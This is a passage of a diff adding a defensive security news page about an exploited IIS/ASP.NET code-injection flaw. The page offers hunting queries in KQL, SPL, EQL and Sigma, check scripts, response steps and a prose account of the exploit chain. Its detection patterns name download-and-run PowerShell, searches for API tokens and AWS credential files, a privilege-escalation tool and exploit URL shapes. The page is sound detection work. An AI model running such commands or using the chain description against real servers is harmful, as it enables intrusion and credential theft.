+    ProcessCommandLine contains "iex(irm(", "Field Effect: download and run in memory",
+    ProcessCommandLine contains "connectionString", "Huntress: secret search",
+    ProcessCommandLine matches regex @"AKIA|sk-ant-|sk-proj-|AIza|hf_|ghp_|xoxb-|\.aws\\credentials", "Seen first-hand: API token search",
+    ProcessCommandLine contains "GodPotato", "Huntress: privilege escalation tool",
+    "w3wp.exe child: review")
+| project Timestamp, DeviceName, AccountName, FileName, ProcessCommandLine,
+    InitiatingProcessFileName, InitiatingProcessCommandLine, Match
+| order by Timestamp asc</code></pre>
+    <p>The compiler footprint. A VB.NET site compiling its own pages does this too, so look for servers that don't usually compile VB, and for bursts:</p>
+    <pre class="code"><code>DeviceProcessEvents
+| where Timestamp &gt; datetime(2026-12-01)
+| where InitiatingProcessFileName =~ "w3wp.exe" and FileName =~ "vbc.exe"
+| summarize Compiles = count(), First = min(Timestamp), Last = max(Timestamp) by DeviceName, Day = bin(Timestamp, 1d)
+| order by Day asc, Compiles desc</code></pre>
+    <p>Files and network indicators:</p>
+    <pre class="code"><code>let iocIps = dynamic(["149.104.111.71"]);
+let iocHosts = dynamic(["kaquanhao.oss-cn-hongkong.aliyuncs.com"]);
+union
+    (DeviceFileEvents
+    | where Timestamp &gt; datetime(2026-12-08)
+    | where (FolderPath startswith @"C:\Windows\Temp\" and FileName matches regex @"(?i)^o_[a-z0-9]{6}\.txt$")
+        or FileName in~ ("gp.exe", "GodPotato-NET4.exe", "zz_probe.txt")
+        or (InitiatingProcessFileName =~ "w3wp.exe" and FileName matches regex @"(?i)\.(aspx|ashx|asmx|config)$")
+    | project Timestamp, DeviceName, Kind = "file", ActionType, Detail = FolderPath,
+        InitiatingProcessFileName, InitiatingProcessCommandLine),
+    (DeviceNetworkEvents
+    | where Timestamp &gt; datetime(2026-12-08)
+    | where RemoteIP in (iocIps) or RemoteUrl has_any (iocHosts)
+    | project Timestamp, DeviceName, Kind = "network", ActionType, Detail = strcat(RemoteIP, " ", RemoteUrl),
+        InitiatingProcessFileName, InitiatingProcessCommandLine)
+| order by Timestamp asc</code></pre>
+
+    <h3 id="hunt-sentinel">Microsoft Sentinel (IIS logs, KQL)</h3>
+    <p>For IIS logs collected into the <code>W3CIISLog</code> table. The process queries above also work in Sentinel if Defender XDR data is connected.</p>
+    <pre class="code"><code>W3CIISLog
+| where TimeGenerated &gt; datetime(2026-12-08)
+| extend Uri = strcat(csUriStem, iff(csUriQuery == "-", "", strcat("?", csUriQuery)))
+| extend Match = case(
+    Uri matches regex @"(?i)Shared(?:[+\s]|%20)Sub(?:[+\s]|%20)New.*HttpContext\.Current\.Response", "VB initializer in the path",
+    Uri matches regex @"(?i)Sub(?:[+\s]|%20)R\(__ctrl\)", "payload wrapper in the path",
+    Uri matches regex @"(?i)(/\.\.\.){7,8}/Windows/WinSxS/[^/]*aspnet_webadmin_b03f5f7f11d50a3a", "dot segments to the WinSxS page",
+    Uri matches regex @"/:(\x{201D}|%E2%80%9D|%e2%80%9d),1\)", "exploit path start",
+    Uri matches regex @"(?i)/o_[a-z0-9]{6}\.txt", "read-back of an o_ output file",
+    strlen(csUriStem) &gt;= 250 and csUriStem matches regex @"/\.{3,}/", "long path with ... segments: review",
+    "")
+| where isnotempty(Match)
+| summarize Requests = count(), Statuses = make_set(scStatus), First = min(TimeGenerated), Last = max(TimeGenerated),
+    Example = take_any(Uri) by Computer, sSiteName, cIP, Match
+| order by First asc</code></pre>
+    <p class="muted-note">For a more thorough request rule, OffSeq publishes <a href="https://github.com/offseq/nemesiis-check/tree/main/queries">KQL and SPL</a> that apply Microsoft's Azure WAF patterns to IIS logs, including how IIS mangles non-ASCII characters when it logs them. We read it; we haven't tested it.</p>
+
+    <h3 id="hunt-splunk">Splunk (SPL)</h3>
+    <p>Process starts from Sysmon (event 1) or Windows Security (event 4688, with command-line auditing on). Field names differ between add-ons, so the query tries the common ones:</p>
+    <pre class="code"><code>index=* ((sourcetype="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1)
+    OR (sourcetype="XmlWinEventLog:Security" EventCode=4688)) earliest="12/08/2026:00:00:00"
+| eval parent=lower(coalesce(ParentImage, ParentProcessName, parent_process_name)),
+       image=lower(coalesce(Image, NewProcessName, process_name)),
+       cmd=coalesce(CommandLine, process)
+| where like(parent, "%w3wp.exe")
+| eval child=mvindex(split(image, "\\"), -1)
+| where in(child, "cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
+    "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe", "vbc.exe")
+| eval finding=case(child=="vbc.exe", "compile (Huntress saw two per exploit request)",
+    match(cmd, "NEMESIIS-RCE"), "one-request check",
+    match(cmd, "(?i)TEMP.o_[a-z0-9]{6}[.]txt"), "run-and-read-back loader",
+    match(cmd, "set /a [0-9]{8}-1"), "arithmetic check",
+    match(cmd, "(?i)echo HG[0-9a-f]{8}"), "random-marker check",
+    match(cmd, "(?i)-EncodedCommand|iex[(]irm[(]"), "PowerShell payload",
+    match(cmd, "(?i)connectionString|GodPotato"), "secret search or privilege escalation",
+    match(cmd, "AKIA|sk-ant-|sk-proj-|AIza|hf_|ghp_|xoxb-|[.]aws.credentials"), "API token search (seen first-hand)",
+    true(), "w3wp.exe child: review")
+| stats count, min(_time) as first, max(_time) as last, values(cmd) as commands by host, child, finding
+| convert ctime(first) ctime(last)</code></pre>
+    <p>IIS logs, with the Splunk Add-on for Microsoft IIS's field names:</p>
+    <pre class="code"><code>index=* sourcetype="ms:iis:*" earliest="12/08/2026:00:00:00"
+| eval uri=cs_uri_stem . if(isnull(cs_uri_query) OR cs_uri_query=="-", "", "?" . cs_uri_query)
+| eval finding=case(
+    match(uri, "(?i)Shared([+ ]|%20)Sub([+ ]|%20)New.*HttpContext[.]Current[.]Response"), "VB initializer in the path",
+    match(uri, "(?i)Sub([+ ]|%20)R[(]__ctrl[)]"), "payload wrapper in the path",
+    match(uri, "(?i)(/[.][.][.]){7,8}/Windows/WinSxS/[^/]*aspnet_webadmin_b03f5f7f11d50a3a"), "dot segments to the WinSxS page",
+    match(uri, "/:(”|%E2%80%9D|%e2%80%9d),1[)]"), "exploit path start",
+    match(uri, "(?i)/o_[a-z0-9]{6}[.]txt"), "read-back of an o_ output file")
+| where isnotnull(finding)
+| stats count, values(sc_status) as statuses, min(_time) as first, max(_time) as last by host, s_sitename, c_ip, finding
+| convert ctime(first) ctime(last)</code></pre>
+
+    <h3 id="hunt-elastic">Elastic Security (EQL)</h3>
+    <p>For Elastic Defend, or Sysmon and Winlogbeat data mapped to ECS. The IIS worker starting a shell or a discovery tool:</p>
+    <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
+  process.parent.name : "w3wp.exe" and
+  process.name : ("cmd.exe", "powershell.exe", "pwsh.exe", "whoami.exe", "hostname.exe", "ipconfig.exe",
+                  "tasklist.exe", "netstat.exe", "net.exe", "net1.exe", "route.exe", "certutil.exe", "findstr.exe")</code></pre>
+    <p>The published command lines, from the worker or a shell it started:</p>
+    <pre class="code"><code>process where host.os.type == "windows" and event.type == "start" and
+  process.parent.name : ("w3wp.exe", "cmd.exe", "powershell.exe") and
+  process.command_line : ("*NEMESIIS-RCE*", "*\\TEMP\\o_*.txt*", "*set /a *-1*", "*echo HG*", "*iex(irm(*",
+                          "*connectionString*AWS_ACCESS_KEY_ID*", "*GodPotato*", "*zz_probe.txt*",
+                          "*findstr*sk-ant-*", "*findstr*AKIA*", "*\\.aws\\credentials*")</code></pre>
+
+    <h3 id="hunt-sigma">Sigma (for everything else)</h3>
+    <p>Sigma rules convert to most SIEM and EDR query languages, including CrowdStrike, SentinelOne, QRadar and Chronicle, with <a href="https://github.com/SigmaHQ/sigma-cli">sigma-cli</a>. Two rules, separated by <code>---</code>:</p>
+    <pre class="code"><code>title: IIS Worker Process Starts a Shell or Discovery Tool (NemesIIS, CVE-2026-142748)
+id: 00b4f0e2-fcc1-4af4-8765-1d8000dae67e
+status: experimental
+description: w3wp.exe starting a command shell, PowerShell or a discovery tool, as seen in exploitation of NemesIIS (CVE-2026-142748) by Huntress and Field Effect in December 2026.
+references:
+  - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
+  - https://zevaryx.github.io/cybersec-hub/news/breaking/nemesiis/
+author: zevaryx cybersec hub
+date: 2026-12-09
+tags:
+  - attack.initial-access
+  - attack.t1190
+  - attack.execution
+  - attack.t1059.001
+  - attack.t1059.003
+  - cve.2026-142748
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection_parent:
+    ParentImage|endswith: '\w3wp.exe'
+  selection_child:
+    Image|endswith:
+      - '\cmd.exe'
+      - '\powershell.exe'
+      - '\pwsh.exe'
+      - '\whoami.exe'
+      - '\hostname.exe'
+      - '\ipconfig.exe'
+      - '\tasklist.exe'
+      - '\netstat.exe'
+      - '\net.exe'
+      - '\net1.exe'
+      - '\route.exe'
+      - '\certutil.exe'
+  condition: selection_parent and selection_child
+falsepositives:
+  - Web applications that run commands by design (some Exchange, SharePoint and in-house apps). Baseline first.
+level: high
+---
+title: NemesIIS Exploitation Command Lines (CVE-2026-142748)
+id: 600be5b7-b6eb-4fcb-b5da-b26319972864
+status: experimental
+description: Command lines from NemesIIS (CVE-2026-142748) exploitation in December 2026, published by Huntress and Field Effect or seen first-hand by the zevaryx cybersec hub.
+references:
+  - https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet
+  - https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748
+author: zevaryx cybersec hub
+date: 2026-12-09
+tags:
+  - attack.execution
+  - attack.t1059.001
+  - attack.t1059.003
+  - cve.2026-142748
+logsource:
+  category: process_creation
+  product: windows
+detection:
+  selection_marker:
+    CommandLine|contains:
+      - 'NEMESIIS-RCE'
+      - 'iex(irm('
+      - 'GodPotato'
+      - 'zz_probe.txt'
+      - '\.aws\credentials'
+  selection_tokens:
+    CommandLine|contains|all:
+      - 'findstr'
+      - 'sk-ant-'
+  selection_loader:
+    CommandLine|re: '(?i)\\TEMP\\o_[a-z0-9]{6}\.txt'
+  selection_math:
+    CommandLine|re: 'set /a \d{8}-1'
+  condition: 1 of selection_*
+falsepositives:
+  - Unlikely
+level: high</code></pre>
+  </section>
+
+  <section id="scripts" class="article-sec" aria-labelledby="scripts-h">
+    <h2 id="scripts-h">PowerShell: check a server</h2>
+    <p>Two read-only scripts. Run them elevated on each IIS server, in Windows PowerShell 5.1 or PowerShell 7. Read them before you run them; they change nothing and send nothing anywhere.</p>
+    <ul class="rules">
+      <li><a href="Test-NemesIIS.ps1" download><b>Test-NemesIIS.ps1</b></a>: whether the December .NET update is installed (Microsoft's KB list, and System.Web.dll against the fixed builds), whether a restart is pending, which sites use legacy path handling, the published files (<code>o_??????.txt</code>, <code>gp.exe</code>, <code>zz_probe.txt</code>), code and config files changed since 8 December, IIS and HTTPERR log lines matching Huntress's patterns, and Security 4688 or Sysmon events where w3wp.exe started a shell.</li>
+      <li><a href="NemesIIS_LeakScope.ps1" download><b>NemesIIS_LeakScope.ps1</b></a>: if a server was exploited, which secrets the attacker's code could have found. It looks where attackers look: secret-looking environment variables (anyone who can run a command can print them), API tokens in recognisable formats (AWS, Anthropic, OpenAI, Google, Hugging Face, GitHub, Slack) and AWS credential files, plus Huntress's published <code>findstr</code> keywords across <code>C:\inetpub</code>, every site folder and .NET's machine-wide config files. It shows which accounts the app pools run as, flags pools running as SYSTEM, and reports where secrets are and how long they are, never the values. It started as a reader's script; we added Huntress's keywords and the account checks.</li>
+    </ul>
+    <pre class="code"><code># from an elevated PowerShell prompt, in the folder you saved them to
+Unblock-File .\Test-NemesIIS.ps1, .\NemesIIS_LeakScope.ps1
+.\Test-NemesIIS.ps1                      # or: .\Test-NemesIIS.ps1 -Since 2026-12-01
+.\NemesIIS_LeakScope.ps1 -OutDir C:\IR   # writes a CSV of locations, not secrets</code></pre>
+    <p class="muted-note">We checked both scripts with the PowerShell parser and tested their logic (version comparison, config parsing, the log patterns against the public exploit request) on PowerShell 7. We haven't run them on an exploited server. A clean result isn't proof: logs roll over, process auditing is often off, and payloads can run in memory. OffSeq's open-source <a href="https://github.com/offseq/nemesiis-check">nemesiis-check</a> toolkit is a good second opinion; we've read its documentation and queries, not run it.</p>
+  </section>
+
+  <section id="check" class="article-sec" aria-labelledby="check-h">
+    <h2 id="check-h">Check a log line or command line</h2>
+    <p>Paste a line from an IIS or HTTPERR log, a WAF log, or a process command line. It's checked in your browser against the published indicators; nothing is sent anywhere.</p>
+    <div class="checker">
+      <label for="line-in">Log line or command line</label>
+      <textarea id="line-in" rows="4" spellcheck="false" autocomplete="off" placeholder="2026-12-09 14:02:11 10.0.0.5 GET /:%E2%80%9D,1)… 443 - 203.0.113.9 - - 200 0 0 912"></textarea>
+      <output id="line-out" for="line-in" aria-live="polite"></output>
+    </div>
+    <p class="muted-note">It tries the line as written and URL-decoded. A match on a request means someone tried; whether it worked depends on the server's patch level and what ran next.</p>
+  </section>
+
+  <section id="compromised" class="article-sec" aria-labelledby="compromised-h">
+    <h2 id="compromised-h">If you find signs of compromise</h2>
+    <p>Patching closes the hole. It doesn't remove anyone already inside. Both Huntress and Field Effect: patch, then check, and treat a hit as a compromise.</p>
+    <ol class="rules numbered">
+      <li><b>Isolate before you reboot.</b> Cut the server off the network first, so follow-on activity stops without losing what's in memory (Huntress).</li>
+      <li><b>Keep the evidence.</b> Copy the IIS and HTTPERR logs and any <code>C:\Windows\TEMP\o_*.txt</code> files: they show which commands ran. Federal agencies: CISA's KEV entry requires forensic triage.</li>
+      <li><b>Look for persistence.</b> New or changed <code>.aspx</code>, <code>.ashx</code> and <code>.config</code> files in web folders, new IIS modules and handlers, new local or domain accounts, and new scheduled tasks.</li>
+      <li><b>Rotate secrets.</b> Everything the application pool could read: connection strings, service account passwords, cloud keys, API tokens. Attackers have been seen searching for exactly these. <a href="NemesIIS_LeakScope.ps1" download>NemesIIS_LeakScope.ps1</a> helps scope it.</li>
+      <li><b>Regenerate ASP.NET machine keys</b> if you confirm compromise, or if the server was also missing the iis2bleed fix, so stolen keys can't be used to forge ViewState after you patch. Patch first: a key rotated while a leak still works can be stolen again. In a web farm, every node needs the new key.</li>
+      <li><b>Rebuild if it went past discovery.</b> Huntress: "If you find anything beyond basic discovery commands, rebuilding the server from a known-good backup is safer than trying to clean it in place." Install both December updates before it goes back online.</li>
+    </ol>
+  </section>
+
+  <section id="how" class="article-sec" aria-labelledby="how-h">
+    <h2 id="how-h">How it works <span class="kind" data-kind="verified">researchers' write-ups, read in full</span></h2>
+    <p><b>In one paragraph.</b> The first time someone asks for an ASP.NET page, the server turns it into program code and compiles it, and it writes the page's file name into that code as a comment-like marker. The file name comes from the web address you asked for, and it isn't escaped. With the right characters in the address, you can close that marker and write your own code after it, and the server compiles and runs it. Huntress's comparison: "a visitors' book that prints whatever name you write, including a line that closes the page and opens a new one."</p>
+    <details class="eli">
+      <summary>The technical version: three bugs chained together</summary>
+      <div class="eli-body">
+        <p>From Searchlight Cyber's full write-up by Adam Kues and VulnCheck's root-cause analysis.</p>
+        <ul class="rules">
+          <li><b>Code injection in the VB.NET code generator.</b> ASP.NET adds <code>#ExternalSource("C:\inetpub\wwwroot\page.aspx",4)</code> lines to generated Visual Basic so errors point at the right line. <code>GenerateLinePragmaStart</code> "does no escaping before placing the FileName". A plain <code>"</code> isn't allowed in a Windows file name, but VB also accepts curly quotes (<code>“ ”</code>) and the full-width <code>＂</code> as quotes, and those are allowed. U+2028, the Unicode line separator, works as a new line.</li>
+          <li><b>A path check that gives up on long paths.</b> With legacy path handling on, .NET treats <code>...</code> as <code>..</code>. ASP.NET's <code>IsSuspiciousPhysicalPath</code> check catches that, except for paths longer than 259 characters, where a hand-written fallback looks only for <code>\..\</code>. Padding the path past 259 characters lets <code>/.../</code> segments through.</li>
+          <li><b>A stale pointer in cookieless-session handling.</b> The ISAPI filter that strips <code>(S(...))</code> tokens from URLs, on by default with ASP.NET 4, remembers where the query string starts and doesn't update that position when it resolves a <code>/..</code> just before the <code>?</code>. Part of the query ends up in the path, which smuggles in characters that are normally blocked and sidesteps the 260-character URL limit.</li>
+        </ul>
+        <p>That gives a route to any <code>.aspx</code> file on disk, but the injection only works on a page compiled as VB. Every Windows install has one: compressed copies of the ASP.NET WebAdmin pages under <code>C:\Windows\WinSxS</code>, which have no language declaration, so ASP.NET compiles them as VB. The injected code goes in a <code>Shared Sub New</code>, a type initializer, which runs before the error that ends the request. The folder name depends on the processor and build, which is why attackers guess several and why <code>x86</code> paths fail on 64-bit servers.</p>
+        <p>Kues: "I never expected that a logic-only preauth RCE would exist on a web server in 2026."</p>
+      </div>
+    </details>
+  </section>
+
+  <section id="iis2bleed" class="article-sec" aria-labelledby="iis2bleed-h">
+    <h2 id="iis2bleed-h">iis2bleed: the other IIS bug this month</h2>
+    <p>CVE-2026-145705, nicknamed "iis2bleed", is a separate flaw in HTTP.sys, Windows' kernel-mode HTTP stack, also fixed on 8 December. Microsoft calls it an out-of-bounds read that lets an unauthenticated attacker "view heap memory from a privileged process", rated Important (CVSS 7.5), "Exploitation Less Likely". <span class="kind" data-kind="reported">reported</span> The researchers' write-ups, which we haven't yet read in full, say it can return an IIS site's <code>web.config</code> over HTTP/2 or HTTP/3 under certain conditions, exposing the ASP.NET machine key; with that key an attacker can forge ViewState and run code. Huntress has "not seen it used in this activity".</p>
+    <p>It's fixed in the <b>Windows cumulative update</b>, not the .NET update: <a href="https://support.microsoft.com/help/5134635">KB5134635</a> for Server 2025, <a href="https://support.microsoft.com/help/5133464">KB5133464</a> for Server 2022, <a href="https://support.microsoft.com/help/5134640">KB5134640</a> for Server 2019 and Windows 10 1809, <a href="https://support.microsoft.com/help/5135566">KB5135566</a> for Windows 11 24H2, 25H2 and 26H2, <a href="https://support.microsoft.com/help/5135564">KB5135564</a> for 26H1, and <a href="https://support.microsoft.com/help/5134642">KB5134642</a> for Windows 10 21H2 and 22H2 (hotpatch versions exist for Server 2025 and Windows 11). Install both updates.</p>
+  </section>
+
+  <section id="ai" class="article-sec" aria-labelledby="ai-h">
+    <h2 id="ai-h">Found with AI</h2>
+    <p>Kues found the flaw "assisted by OpenAI's Daybreak models", and Searchlight and OpenAI reported it to Microsoft together on 2 December; Microsoft shipped the fix six days later. In his write-up, Kues says a model he tried in August didn't find "anything crazy worth reporting"; two months later a newer one did, "with a lot of handholding and direction". His conclusion: "a strong vulnerability research background and strong fundamentals are still crucial to squeezing the most out of these new models." Beaumont calls it "the first real and impactful AI assisted security vulnerability", BleepingComputer reports.</p>
+    <p>The defensive lesson is older than AI. Beaumont, quoted by Help Net Security: "You do not need to buy AI tooling to spot this, nor fight AI with AI. Just have security controls: action alerts from IIS webservers, and calmly patch." A web server that suddenly runs <code>whoami</code> has looked like this for twenty years.</p>
+  </section>
+
+  <section id="timeline" class="article-sec" aria-labelledby="timeline-h">
+    <h2 id="timeline-h">Timeline</h2>
+    <ol class="timeline">
+      <li><b>August 2026</b>: Kues reviews IIS with an earlier model and finds nothing worth reporting. <span class="kind" data-kind="verified">Searchlight</span></li>
+      <li><b>2 Dec</b>: Searchlight Cyber and OpenAI report the flaw to Microsoft. <span class="kind" data-kind="verified">Searchlight</span></li>
+      <li><b>8 Dec</b>: Patch Tuesday. Microsoft publishes CVE-2026-142748 and the .NET Framework updates, and Azure WAF rules. Searchlight announces NemesIIS without details; VulnCheck publishes a root-cause analysis with a basic proof of concept. <span class="kind" data-kind="verified">Microsoft, Searchlight, VulnCheck</span></li>
+      <li><b>8 Dec, 23:24 UTC</b>: earliest exploitation GreyNoise recorded. <span class="kind" data-kind="reported">via Searchlight, BleepingComputer</span></li>
+      <li><b>9 Dec</b>: Searchlight publishes its full write-up. Huntress, Field Effect, VulnCheck and watchTowr report exploitation; CISA adds the CVE to the KEV catalog. <span class="kind" data-kind="verified">all read</span></li>
+      <li><b>9 Dec, 16:37 UTC</b>: Huntress counts more than 532 servers in about 465 organizations. <span class="kind" data-kind="verified">Huntress</span></li>
+    </ol>
+    <h3 id="timeline-next">What's coming</h3>
+    <ol class="timeline future">
+      <li data-kind="scheduled"><b>12 Dec</b>: CISA's deadline for federal agencies. <span class="kind" data-kind="scheduled">scheduled</span></li>
+    </ol>
+  </section>
+
+  <section id="updates" class="article-sec" aria-labelledby="updates-h">
+    <h2 id="updates-h">Update log</h2>
+    <p class="muted-note">Newest first. Every update also appears in the <a href="../../../feed.xml">RSS feed</a>.</p>
+    <ol class="update-log">
+      <li id="u-2026-12-09-1246"><time datetime="2026-12-09T12:46:00-07:00">9 Dec 2026, 12:46 MST</time> First published. Read in full: Huntress's report with its 9 December update, Field Effect's report, Searchlight Cyber's announcement and full write-up, VulnCheck's analysis, watchTowr's page, Microsoft's advisory, Azure WAF rules and Exchange team post, CISA's KEV entry and NVD's record. GreyNoise, Previdian and Blackpoint numbers are via BleepingComputer. The hunting queries and scripts are ours, written from the published indicators and from what we've seen first-hand on affected servers: attackers printing environment variables, searching config files for API tokens and reading AWS credential files.</li>
+    </ol>
+  </section>
+
+  <section id="sources" class="article-sec" aria-labelledby="sources-h">
+    <h2 id="sources-h">Sources</h2>
+    <h3>Primary</h3>
+    <ul class="sources">
+      <li>Microsoft Security Response Center: <a href="https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-142748">CVE-2026-142748, .NET Framework Remote Code Execution Vulnerability</a> (revision 2, 9 Dec 2026; read in full, with the affected-products table) and <a href="https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-145705">CVE-2026-145705, HTTP.sys Information Disclosure Vulnerability</a></li>
+      <li>Microsoft Azure Network Security blog, 8 Dec 2026: <a href="https://techcommunity.microsoft.com/blog/azurenetworksecurityblog/addressing-cve-2026-142748-upgrade-guidance-and-azure-waf-mitigations/4580359">"Addressing CVE-2026-142748: upgrade guidance and Azure WAF mitigations"</a> (read in full)</li>
+      <li>Microsoft Exchange Team, 8 Dec 2026, updated 9 Dec: <a href="https://techcommunity.microsoft.com/blog/exchange/released-december-2026-exchange-server-security-updates/4579442">"Released: December 2026 Exchange Server Security Updates"</a> (read in full)</li>
+      <li>CISA: <a href="https://www.cisa.gov/known-exploited-vulnerabilities-catalog">Known Exploited Vulnerabilities catalog</a>, CVE-2026-142748 added 9 Dec 2026, due 12 Dec (read in the catalog's JSON feed); NVD: <a href="https://nvd.nist.gov/vuln/detail/CVE-2026-142748">CVE-2026-142748</a></li>
+      <li>Searchlight Cyber (Adam Kues), 8 Dec 2026: <a href="https://www.slcyber.io/research/nemesiis">"NemesIIS: Pre-Authentication Remote Code Execution in Microsoft IIS and ASP.NET Framework"</a>; 9 Dec 2026: <a href="https://www.slcyber.io/research/nemesiis-writeup">"NemesIIS: The Path to RCE in Microsoft IIS"</a> (both read in full)</li>
+      <li>Huntress (Cristian Poenaru, Ben Bernstein, Lindsey O'Donnell-Welch), 9 Dec 2026: <a href="https://www.huntress.com/blog/nemesiis-exploitation-iis-aspnet">"Exploitation of NemesIIS (CVE-2026-142748) Targets IIS Servers Running ASP.NET"</a> (read in full, with its 12pm ET update)</li>
+      <li>Field Effect, 9 Dec 2026: <a href="https://fieldeffect.com/blog/mass-exploitation-nemesiis-cve-2026-142748">"Mass exploitation of NemesIIS (CVE-2026-142748) against IIS servers"</a> (read in full, updated version)</li>
+      <li>VulnCheck, 8 Dec 2026: <a href="https://www.vulncheck.com/blog/cve-2026-142748-nemesiis">"CVE-2026-142748: Microsoft .NET Framework RCE Analysis"</a> (read in full, with its Snort and Suricata rules)</li>
+      <li>watchTowr, 8 Dec 2026, updated 9 Dec: <a href="https://watchtowr.com/intelligence/nemesiis-microsoft-iis-remote-code-execution-cve-2026-142748/">"Microsoft IIS ASP.NET Remote Code Execution (NemesIIS CVE-2026-142748)"</a> (read in full)</li>
+      <li>Corelight: <a href="https://corelight.com/blog/nemesiis-cve-2026-142748-iis-aspnet-detections">"Corelight detections for NemesIIS (CVE-2026-142748)"</a> (read in full)</li>
+      <li>Kevin Beaumont on Mastodon, 8 and 9 Dec 2026: <a href="https://cyberplace.social/@GossiTheDog/117752480022771217">"get CVE-2026-142748 on your radar for immediate patching"</a>, <a href="https://cyberplace.social/@GossiTheDog/117757910369298535">"x86 folder paths don’t work on AMD64"</a>, <a href="https://cyberplace.social/@GossiTheDog/117754936576169440">"hello 1998 security"</a> (read in full). His <a href="https://doublepulsar.com/nemesiis-the-first-real-and-impactful-ai-assisted-security-vulnerability-d9ba7ec8c380">blog post on DoublePulsar</a> blocked our download; we quote it only via Help Net Security and BleepingComputer.</li>
+    </ul>
+    <h3>Tools and rule round-ups</h3>
+    <ul class="sources">
+      <li>OffSeq: <a href="https://github.com/offseq/nemesiis-check">nemesiis-check</a> (README and queries read; not run) and <a href="https://nemesiis.org/guides/waf-and-ids-rules/">"WAF and IDS rules for NemesIIS"</a> (read in full). OffSeq is an independent firm in Riga that runs nemesiis.org.</li>
+      <li>Akamai: <a href="https://www.akamai.com/blog/security-research/cve-2026-142748-unauthenticated-rce-nemesiis">"CVE-2026-142748: Defending Against Unauthenticated RCE (NemesIIS)"</a> (blocked our download; rule number from OffSeq and other write-ups)</li>
+    </ul>
+    <h3>Reporting</h3>
+    <ul class="sources">
+      <li>BleepingComputer (Ionut Ilascu), updated 9 Dec 2026: <a href="https://www.bleepingcomputer.com/news/security/nemesiis-flaw-exposes-microsoft-iis-servers-to-zero-click-attacks/">"NemesIIS flaw exposes Microsoft IIS servers to zero-click attacks"</a> (read in full; GreyNoise, Previdian, Blackpoint, OpenAI's SharePoint test)</li>
+      <li>Help Net Security, 9 Dec 2026: <a href="https://www.helpnetsecurity.com/2026/12/09/nemesiis-cve-2026-142748-december-2026-patch-tuesday/">"Microsoft fixes NemesIIS, a one-request RCE hitting IIS, SharePoint and Exchange"</a> (read in full; Beaumont's advice)</li>
+    </ul>
+  </section>
+
+  <section class="article-sec related" aria-labelledby="related-h">
+    <h2 id="related-h" class="hub-h2">Go deeper</h2>
+    <ul class="related-list">
+      <li><a href="../../../talks/vulnerability-management/">Vulnerability Management</a>: KEV, EPSS and exposure, and patching fast without breaking things.</li>
+      <li><a href="../../../talks/detection-engineering/">Detection Engineering</a>: turning indicators like these into rules that last.</li>
+      <li><a href="../../../talks/logging-and-incident-response/">Logging and Incident Response</a>: what to keep, and what to do when a hunt finds something.</li>
+      <li><a href="../../../talks/secrets-management/">Secrets Management</a>: why a connection string in web.config is a bad day waiting to happen.</li>
+      <li><a href="../../">All news</a> · <a href="../../../">The hub</a></li>
+    </ul>
+  </section>
+</main>
+
+<footer class="hub-foot">
+  <div class="hub-wrap">
+    <p>Made by <a href="https://github.com/zevaryx">zevaryx</a>. Breaking stories change: everything here is checked against the sources listed, as of the "last updated" time at the top. Corrections welcome in <a href="https://github.com/zevaryx/cybersec-hub/discussions">GitHub Discussions</a>.</p>
+    <p><a href="../../../feed.xml">RSS feed</a> · Fonts: Chakra Petch and JetBrains Mono (SIL Open Font License).</p>
+  </div>
+</footer>
+<script src="app.js"></script>
+<script src="../../../update-log.js"></script>
+</body>
+</html>
